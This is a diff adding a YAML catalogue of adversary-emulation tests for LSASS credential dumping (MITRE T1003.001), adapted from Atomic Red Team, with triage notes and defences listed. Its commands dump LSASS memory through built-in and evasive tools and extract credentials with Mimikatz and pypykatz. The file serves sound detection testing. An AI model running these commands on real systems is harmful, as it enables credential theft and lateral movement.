@@ -1,0 +1,713 @@
+attack_technique: T1003.001
+display_name: "OS Credential Dumping: LSASS Memory"
+tactics: [credential-access]
+description: |
+  Adversaries read the memory of the Local Security Authority Subsystem Service
+  (LSASS, `lsass.exe`) to steal credentials. LSASS keeps the credentials of users
+  who have logged on to the host so it can authenticate them to network
+  resources: NTLM hashes, Kerberos tickets and keys, and on older or
+  misconfigured systems clear-text passwords (WDigest).
+
+  With administrator or SYSTEM rights, an attacker can open `lsass.exe` and
+  either read credentials straight from memory (Mimikatz, pypykatz) or write a
+  dump file and extract the credentials later, often on their own machine. The
+  dump can be made with built-in Windows components (comsvcs.dll, Task Manager,
+  rdrleakdiag.exe, createdump.exe), signed administration tools (ProcDump), or
+  offensive tools built to avoid detection (Dumpert, NanoDump, xordump).
+
+  Stolen credentials are then reused for lateral movement and privilege
+  escalation, which makes LSASS access one of the most important behaviours
+  for a SOC to detect.
+defenses:
+  - Credential Guard, which isolates secrets from LSASS in a virtualisation-based security enclave.
+  - LSA protection (RunAsPPL), which runs LSASS as a protected process that ordinary admin processes cannot open.
+  - The Microsoft Defender attack surface reduction rule "Block credential stealing from the Windows local security authority subsystem".
+  - Disabling WDigest credential caching (UseLogonCredential = 0), so clear-text passwords are not kept in memory.
+  - Limiting who holds local administrator rights and the debug privilege (SeDebugPrivilege).
+tests:
+  - id: 4b2c96b2-6bc7-4fd5-ba74-45b964acc200
+    name: LSASS dump with comsvcs.dll MiniDump
+    description: >
+      Uses the built-in comsvcs.dll MiniDump export through rundll32 to write a
+      full memory dump of lsass.exe to disk. No third-party tools are needed,
+      which is why this living-off-the-land method is popular with intrusion
+      operators. The dump contains credential material: run only on lab hosts.
+    source:
+      type: art
+      art_guid: 2536dee2-12fb-459a-8c37-971844fa73be
+      art_name: "Dump LSASS.exe Memory using comsvcs.dll"
+      changes: "Dump path is an input; the test fails if no dump is written; cleanup is verified."
+    platforms: [windows]
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dump_file:
+        description: Where the dump is written.
+        type: path
+        default: $env:TEMP\simtest-lsass-comsvcs.dmp
+    execute:
+      shell: powershell
+      command: |
+        $lsassPid = (Get-Process -Name lsass).Id
+        & "$env:SystemRoot\System32\rundll32.exe" "$env:SystemRoot\System32\comsvcs.dll", MiniDump $lsassPid "#{dump_file}" full
+        Start-Sleep -Seconds 2
+        if (-not (Test-Path "#{dump_file}")) { Write-Error "dump not created (blocked?)"; exit 1 }
+    success_criteria: "A full memory dump of lsass.exe exists at dump_file after rundll32 returns."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{dump_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{dump_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: >
+        Identify the parent process and the logged-on user. Look for the dump
+        file being read, compressed or copied off the host afterwards.
+      false_positives: Very rare. Some support tooling dumps processes, but almost never lsass.exe through comsvcs.dll.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+
+  - id: c0bccb67-9188-4d5d-9a60-bbd970a486e7
+    name: LSASS dump with Sysinternals ProcDump
+    description: >
+      Uses the signed Sysinternals ProcDump binary to write a full memory dump
+      of lsass.exe. ProcDump is fetched, hash-checked and staged by the runner
+      from deps/manifest.yaml. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 0be2230c-9ab3-4ac2-8826-3199b9a0ebf8
+      art_name: "Dump LSASS.exe Memory using ProcDump"
+      changes: "ProcDump comes from the hash-pinned manifest instead of an unversioned download; success and cleanup are checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dump_file:
+        description: Where the dump is written.
+        type: path
+        default: $env:TEMP\simtest-lsass-procdump.dmp
+    dependencies:
+      - tool: procdump
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:procdump}" -accepteula -ma lsass.exe "#{dump_file}"
+        if (-not (Test-Path "#{dump_file}")) { Write-Error "dump not created (blocked?)"; exit 1 }
+    success_criteria: "ProcDump writes a full memory dump of lsass.exe to dump_file."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{dump_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{dump_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Check whether ProcDump was renamed (compare OriginalFileName) and where the dump went.
+      false_positives: Administrators troubleshooting crashes, but almost never against lsass.exe.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://learn.microsoft.com/sysinternals/downloads/procdump
+
+  - id: c6208290-1658-49ad-bace-ace4d26d42e2
+    name: LSASS mini dump with Sysinternals ProcDump
+    description: >
+      Same as the ProcDump full dump, but uses -mm to write a much smaller mini
+      dump of lsass.exe. Detections that look only for -ma miss this variant.
+      Adapted from Atomic Red Team T1003.001 test 9. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 7cede33f-0acd-44ef-9774-15511300b24b
+      art_name: "Create Mini Dump of LSASS.exe using ProcDump"
+      changes: "ProcDump comes from the hash-pinned manifest; success and cleanup are checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dump_file:
+        description: Where the dump is written.
+        type: path
+        default: $env:TEMP\simtest-lsass-procdump-mini.dmp
+    dependencies:
+      - tool: procdump
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:procdump}" -accepteula -mm lsass.exe "#{dump_file}"
+        if (-not (Test-Path "#{dump_file}")) { Write-Error "dump not created (blocked?)"; exit 1 }
+    success_criteria: "ProcDump writes a mini dump of lsass.exe to dump_file."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{dump_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{dump_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Same as the full ProcDump test. Check the command line for -mm or -ma and where the dump went.
+      false_positives: Administrators troubleshooting crashes, but almost never against lsass.exe.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: 9d475a69-f0ec-40b5-8b29-9d47e6aa085c
+    name: LSASS dump with NanoDump
+    description: >
+      Uses NanoDump to write a dump of lsass.exe. NanoDump avoids common API
+      calls and by default writes the dump with an invalid signature to evade
+      file scanning. NanoDump is fetched, hash-checked and staged by the runner.
+      Adapted from Atomic Red Team T1003.001 test 4. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: dddd4aca-bbed-46f0-984d-e4c5971c51ea
+      art_name: "Dump LSASS.exe Memory using NanoDump"
+      changes: "NanoDump comes from the hash-pinned manifest; dump path is an input; success and cleanup are checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dump_file:
+        description: Where the dump is written.
+        type: path
+        default: $env:TEMP\simtest-lsass-nanodump.dmp
+    dependencies:
+      - tool: nanodump
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:nanodump}" -w "#{dump_file}"
+        if (-not (Test-Path "#{dump_file}")) { Write-Error "dump not created (blocked?)"; exit 1 }
+    success_criteria: "NanoDump writes a dump of lsass.exe to dump_file."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{dump_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{dump_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Look for an unsigned or renamed binary opening lsass.exe, and a .dmp file whose header is not MDMP.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/fortra/nanodump
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: 40f73f2f-b3c8-4f92-8b17-aa15b56becf4
+    name: LSASS dump through Silent Process Exit (NanoDump)
+    description: >
+      Uses NanoDump's --silent-process-exit mode. It sets the SilentProcessExit
+      registry keys for lsass.exe and triggers a silent exit report, so
+      WerFault.exe writes the dump instead of the attacking process. Cleanup
+      removes the dump folder and any SilentProcessExit settings left behind.
+      Adapted from Atomic Red Team T1003.001 test 14. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: eb5adf16-b601-4926-bca7-dad22adffb37
+      art_name: "Dump LSASS.exe Memory through Silent Process Exit"
+      changes: "Cleanup also removes the SilentProcessExit registry settings and is verified; success is checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      output_folder:
+        description: Folder WerFault writes the dump into.
+        type: path
+        default: $env:TEMP\simtest-silent-process-exit
+    dependencies:
+      - tool: nanodump
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{output_folder}" | Out-Null
+        & "#{tool:nanodump}" --silent-process-exit "#{output_folder}"
+        Start-Sleep -Seconds 5
+        if (-not (Get-ChildItem -Path "#{output_folder}" -Filter *.dmp -Recurse -ErrorAction SilentlyContinue)) {
+            Write-Error "no dump created (blocked?)"; exit 1
+        }
+    success_criteria: "WerFault.exe writes at least one .dmp file of lsass.exe into output_folder."
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "#{output_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item -Path 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\lsass.exe' -Recurse -Force -ErrorAction SilentlyContinue
+        # Only remove GlobalFlag if it is exactly the silent-exit monitoring flag (0x200).
+        # The lsass.exe IFEO key itself may hold legitimate settings such as AuditLevel, so it is left in place.
+        $ifeo = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\lsass.exe'
+        if ((Get-ItemProperty -Path $ifeo -Name GlobalFlag -ErrorAction SilentlyContinue).GlobalFlag -eq 0x200) {
+            Remove-ItemProperty -Path $ifeo -Name GlobalFlag -Force
+        }
+      verify: |
+        $spe = 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\lsass.exe'
+        if ((Test-Path "#{output_folder}") -or (Test-Path $spe)) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: >
+        Look for WerFault.exe opening lsass.exe and writes to the SilentProcessExit
+        and Image File Execution Options keys for lsass.exe. The process that set
+        the keys is the real culprit, not WerFault.
+      false_positives: Very rare. Silent Process Exit monitoring is almost never configured for lsass.exe legitimately.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/fortra/nanodump
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: 87c87e6a-a64e-4170-9f39-1b39098a4a0c
+    name: LSASS dump with createdump.exe from the .NET runtime
+    description: >
+      Uses createdump.exe, which ships with the .NET runtime and is signed by
+      Microsoft, to write a full dump of lsass.exe. Needs a .NET runtime under
+      Program Files\dotnet; the test is skipped if none matches dotnet_version.
+      Adapted from Atomic Red Team T1003.001 test 11. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 9d0072c8-7cca-45c4-bd14-f852cfa35cf0
+      art_name: "Dump LSASS with createdump.exe from .Net v5"
+      changes: "Checks for a .NET runtime instead of installing one with winget; runtime version is an input."
+    platforms: [windows]
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dump_file:
+        description: Where the dump is written.
+        type: path
+        default: $env:TEMP\simtest-lsass-createdump.dmp
+      dotnet_version:
+        description: >
+          Runtime folder pattern under Microsoft.NETCore.App. The default matches
+          .NET 5 like Atomic Red Team; use * to try any installed runtime.
+        type: string
+        default: "5.*"
+    dependencies:
+      - check: |
+          if (Get-ChildItem -Path "$env:ProgramFiles\dotnet\shared\Microsoft.NETCore.App\#{dotnet_version}\createdump.exe" -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: A .NET runtime matching dotnet_version is installed (createdump.exe present)
+    execute:
+      shell: powershell
+      command: |
+        $createdump = Get-ChildItem -Path "$env:ProgramFiles\dotnet\shared\Microsoft.NETCore.App\#{dotnet_version}\createdump.exe" | Select-Object -Last 1
+        & $createdump.FullName -u -f "#{dump_file}" (Get-Process -Name lsass).Id
+        if (-not (Test-Path "#{dump_file}")) { Write-Error "dump not created (blocked?)"; exit 1 }
+    success_criteria: "createdump.exe writes a full dump of lsass.exe to dump_file."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{dump_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{dump_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: createdump.exe targeting lsass.exe is never normal. Check the parent process and where the dump went.
+      false_positives: None expected for lsass.exe. createdump is normally used on crashing .NET apps.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: c3fdbb37-6ee8-4675-9618-def05c250542
+    name: LSASS dump with rdrleakdiag.exe
+    description: >
+      Uses rdrleakdiag.exe, a built-in Windows resource-leak diagnostic tool, to
+      write a full memory dump of lsass.exe into a folder. No third-party tools
+      are needed. The test is skipped if rdrleakdiag.exe is not present.
+      Adapted from Atomic Red Team T1003.001 test 13. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 47a539d1-61b9-4364-bf49-a68bc2a95ef0
+      art_name: "Dump LSASS.exe using lolbin rdrleakdiag.exe"
+      changes: "Output folder is an input; success and cleanup are checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      output_folder:
+        description: Folder rdrleakdiag writes the dump into.
+        type: path
+        default: $env:TEMP\simtest-rdrleakdiag
+    dependencies:
+      - check: |
+          if ((Test-Path "$env:SystemRoot\System32\rdrleakdiag.exe") -or (Test-Path "$env:SystemRoot\SysWOW64\rdrleakdiag.exe")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: rdrleakdiag.exe exists in System32 or SysWOW64
+    execute:
+      shell: powershell
+      command: |
+        $binary = @("$env:SystemRoot\System32\rdrleakdiag.exe", "$env:SystemRoot\SysWOW64\rdrleakdiag.exe") |
+            Where-Object { Test-Path $_ } | Select-Object -First 1
+        New-Item -ItemType Directory -Force -Path "#{output_folder}" | Out-Null
+        & $binary /p (Get-Process -Name lsass).Id /o "#{output_folder}" /fullmemdmp /wait 1
+        Start-Sleep -Seconds 3
+        if (-not (Get-ChildItem -Path "#{output_folder}" -Filter *.dmp -Recurse -ErrorAction SilentlyContinue)) {
+            Write-Error "no dump created (blocked?)"; exit 1
+        }
+    success_criteria: "rdrleakdiag.exe writes at least one .dmp file into output_folder."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{output_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{output_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: rdrleakdiag.exe with /fullmemdmp against lsass.exe is never normal. Check the parent process and the output folder.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  # ------------------------------------------------------------------
+  # Remaining Atomic Red Team procedures
+  # ------------------------------------------------------------------
+
+  - id: 59433232-7493-4b0f-a650-9af349a7c353
+    name: LSASS dump with Dumpert (direct system calls)
+    description: >
+      Uses Outflank Dumpert, which calls the kernel through direct system calls
+      and unhooks APIs to avoid user-mode EDR hooks. Dumpert always writes to
+      C:\Windows\Temp\dumpert.dmp. Adapted from Atomic Red Team T1003.001 test 3.
+      Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 7ae7102c-a099-45c8-b985-4c7a2d05790d
+      art_name: "Dump LSASS.exe Memory using direct system calls and API unhooking"
+      changes: "Dumpert comes from the hash-pinned manifest; success and cleanup are checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: dumpert
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:dumpert}"
+        Start-Sleep -Seconds 2
+        if (-not (Test-Path "$env:SystemRoot\Temp\dumpert.dmp")) { Write-Error "dump not created (blocked?)"; exit 1 }
+    success_criteria: "Dumpert writes C:\\Windows\\Temp\\dumpert.dmp."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "$env:SystemRoot\Temp\dumpert.dmp" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:SystemRoot\Temp\dumpert.dmp") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Direct system calls bypass user-mode hooks, so rely on kernel telemetry (ETW threat intelligence, handle access to lsass.exe).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/outflanknl/Dumpert
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: 455a0f39-6c1f-4445-904f-5c20f5e4dcb6
+    name: LSASS dump with Task Manager (manual)
+    description: >
+      A hands-on-keyboard dump through the Task Manager GUI, as an intruder on
+      an RDP session would do it. Run with --include-manual and the runner walks
+      you through the steps, then cleans up. Cleanup assumes you use the same
+      account the runner uses. Adapted from Atomic Red Team T1003.001 test 5.
+    source:
+      type: art
+      art_guid: dea6c349-f1c6-44f3-87a1-1ed33a59a607
+      art_name: "Dump LSASS.exe Memory using Windows Task Manager"
+      changes: "Guided with --include-manual; cleanup is automated and verified."
+    platforms: [windows]
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    execute:
+      shell: manual
+      command: |
+        1. Open Task Manager as an administrator (right-click taskmgr.exe, Run as administrator).
+        2. Go to the Details tab and find lsass.exe.
+        3. Right-click lsass.exe and choose "Create memory dump file" (Windows 11) or "Create dump file" (Windows 10).
+        4. Note the path in the dialog. It is normally %LOCALAPPDATA%\Temp\lsass.DMP.
+    success_criteria: "Task Manager reports the dump file was created, normally %LOCALAPPDATA%\\Temp\\lsass.DMP."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "$env:LOCALAPPDATA\Temp\lsass.DMP" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:LOCALAPPDATA\Temp\lsass.DMP") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Taskmgr.exe opening lsass.exe and writing lsass.DMP. Check who was logged on interactively at the time.
+      false_positives: Support staff creating dumps for Microsoft cases, but almost never of lsass.exe.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: 299f369a-669f-483e-b6d5-76e578ed882e
+    name: Credential extraction from an LSASS dump with Mimikatz
+    description: >
+      Creates an LSASS dump with comsvcs.dll, then parses it with Mimikatz
+      (sekurlsa::minidump). Atomic Red Team expects you to create the dump by
+      hand first; this version makes the dump itself so it runs unattended.
+      Prints credentials, so its output is never stored. Adapted from Atomic Red
+      Team T1003.001 test 6. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 453acf13-1dbd-47d7-b28a-172ce9228023
+      art_name: "Offline Credential Theft With Mimikatz"
+      changes: "Creates its own dump first so it runs unattended; output is never stored; fails unless credentials are read."
+    platforms: [windows]
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dump_file:
+        description: Where the dump is written before Mimikatz reads it.
+        type: path
+        default: $env:TEMP\simtest-lsass-offline.dmp
+    dependencies:
+      - tool: mimikatz
+    execute:
+      shell: powershell
+      command: |
+        $lsassPid = (Get-Process -Name lsass).Id
+        & "$env:SystemRoot\System32\rundll32.exe" "$env:SystemRoot\System32\comsvcs.dll", MiniDump $lsassPid "#{dump_file}" full
+        Start-Sleep -Seconds 2
+        if (-not (Test-Path "#{dump_file}")) { Write-Error "dump not created (blocked?)"; exit 1 }
+        $output = & "#{tool:mimikatz}" "sekurlsa::minidump #{dump_file}" "sekurlsa::logonpasswords full" "exit" 2>&1 | Out-String
+        Write-Output $output
+        if ($output -notmatch 'Authentication Id') { Write-Error "Mimikatz read no logon sessions from the dump"; exit 1 }
+    sensitive_output: true
+    success_criteria: "The dump is created and Mimikatz lists at least one logon session (\"Authentication Id\") from it."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{dump_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{dump_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Two stages to find. The dump creation (rundll32 + comsvcs) and mimikatz.exe or a renamed copy reading a .dmp file.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/gentilkiwi/mimikatz
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: 1f8251d5-0eef-4c9e-b426-61296cdea614
+    name: Live LSASS read with pypykatz
+    description: >
+      Uses pypykatz, a pure-Python Mimikatz, to read credentials from the live
+      LSASS process. Needs Python 3 with pypykatz already installed on the
+      target (py -m pip install pypykatz); the test is skipped otherwise.
+      Atomic Red Team installs Python silently from python.org instead.
+      Prints credentials, so its output is never stored. Adapted from Atomic
+      Red Team T1003.001 test 7. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: c37bc535-5c62-4195-9cc3-0517673171d8
+      art_name: "LSASS read with pypykatz"
+      changes: "Checks for Python and pypykatz instead of installing Python silently; drops ART's cleanup, which deleted another test's file."
+    platforms: [windows]
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: |
+          if (Get-Command py -ErrorAction SilentlyContinue) { py -3 -m pypykatz -h *> $null; exit $LASTEXITCODE } else { exit 1 }
+        shell: powershell
+        description: Python 3 with pypykatz is installed (py -m pip install pypykatz)
+    execute:
+      shell: powershell
+      command: |
+        $output = py -3 -m pypykatz live lsa 2>&1 | Out-String
+        Write-Output $output
+        if ($output -notmatch 'LogonSession') { Write-Error "pypykatz read no logon sessions"; exit 1 }
+    sensitive_output: true
+    success_criteria: "pypykatz lists at least one logon session from the live LSASS process."
+    cleanup:
+      shell: powershell
+      command: Write-Output "pypykatz live lsa writes nothing to disk"
+    analyst_notes:
+      triage: python.exe opening lsass.exe with read access is the key signal. Check how Python and pypykatz got onto the host.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/skelsec/pypykatz
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: e1151dc1-57dc-4f06-9b48-c3d9f4442ae8
+    name: LSASS dump with Out-Minidump.ps1
+    description: >
+      Loads PowerSploit's Out-Minidump.ps1 and dumps lsass.exe through
+      MiniDumpWriteDump from inside PowerShell. Atomic Red Team downloads the
+      script straight into memory; here it is staged by the runner and loaded
+      from disk, so AMSI and script block logging still see it. Adapted from
+      Atomic Red Team T1003.001 test 8. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 6502c8f0-b775-4dbd-9193-1298f56b6781
+      art_name: "Dump LSASS.exe Memory using Out-Minidump.ps1"
+      changes: "Script comes from the hash-pinned manifest instead of being downloaded into memory; success and cleanup are checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      output_folder:
+        description: Folder the dump is written into.
+        type: path
+        default: $env:TEMP\simtest-out-minidump
+    dependencies:
+      - tool: out-minidump
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{output_folder}" | Out-Null
+        . "#{tool:out-minidump}"
+        Get-Process -Name lsass | Out-Minidump -DumpFilePath "#{output_folder}"
+        if (-not (Get-ChildItem -Path "#{output_folder}" -Filter *.dmp -ErrorAction SilentlyContinue)) {
+            Write-Error "no dump created (blocked?)"; exit 1
+        }
+    success_criteria: "Out-Minidump writes at least one .dmp file into output_folder."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{output_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{output_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Look for script block logging (4104) containing MiniDumpWriteDump and powershell.exe opening lsass.exe.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/PowerShellMafia/PowerSploit
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: ac4cd822-5b63-4827-8eba-414e502b2645
+    name: In-memory Mimikatz with Invoke-Mimikatz
+    description: >
+      Loads PowerSploit's Invoke-Mimikatz into PowerShell memory and runs
+      -DumpCreds, so no Mimikatz binary touches the disk. Atomic Red Team
+      downloads the script from GitHub at run time; here the runner stages a
+      hash-checked copy and it is executed in memory with Invoke-Expression.
+      AMSI usually blocks it, which is recorded as PREVENTED. Prints
+      credentials, so its output is never stored. Adapted from Atomic Red Team
+      T1003.001 test 10. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 66fb0bc1-3c3f-47e9-a298-550ecfefacbc
+      art_name: "Powershell Mimikatz"
+      changes: "Script comes from the hash-pinned manifest and runs in memory; output is never stored; fails unless credentials are read."
+    platforms: [windows]
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: invoke-mimikatz
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:invoke-mimikatz}")
+        $output = Invoke-Mimikatz -DumpCreds 2>&1 | Out-String
+        Write-Output $output
+        if ($output -notmatch 'Authentication Id') { Write-Error "Invoke-Mimikatz read no logon sessions"; exit 1 }
+    sensitive_output: true
+    success_criteria: "Invoke-Mimikatz lists at least one logon session (\"Authentication Id\")."
+    cleanup:
+      shell: powershell
+      command: Write-Output "Invoke-Mimikatz runs in memory and writes nothing to disk"
+    analyst_notes:
+      triage: Script block logging (4104) and AMSI events show the script. powershell.exe opening lsass.exe confirms it ran.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/PowerShellMafia/PowerSploit
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
+
+  - id: 05e7b509-7159-4cb3-a3fd-db5022d5ceba
+    name: XOR-encoded LSASS dump with xordump
+    description: >
+      Uses xordump, which dumps lsass.exe through functions imported from
+      Microsoft DLLs and XOR-encodes the dump so file scanners don't recognise
+      it. Atomic Red Team's description and default path disagree; this
+      version writes to the path in dump_file. Adapted from Atomic Red Team
+      T1003.001 test 12. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 86fc3f40-237f-4701-b155-81c01c48d697
+      art_name: "Dump LSASS.exe using imported Microsoft DLLs"
+      changes: "Fixes ART's mismatch between description and output path; XOR key is passed as text; success and cleanup are checked."
+    platforms: [windows]
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      dump_file:
+        description: Where the encoded dump is written.
+        type: path
+        default: $env:TEMP\simtest-lsass-xordump.dmp
+      xor_key:
+        description: Single-byte XOR key. Quoted so PowerShell passes it as text, not as a number.
+        type: string
+        default: "0x41"
+    dependencies:
+      - tool: xordump
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:xordump}" -out "#{dump_file}" -x '#{xor_key}'
+        if (-not (Test-Path "#{dump_file}")) { Write-Error "dump not created (blocked?)"; exit 1 }
+    success_criteria: "xordump writes the XOR-encoded dump to dump_file."
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{dump_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{dump_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: The dump will not start with MDMP, so file-based rules miss it. Rely on the process opening lsass.exe.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1003/001/
+      - https://github.com/audibleblink/xordump
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.001/T1003.001.yaml
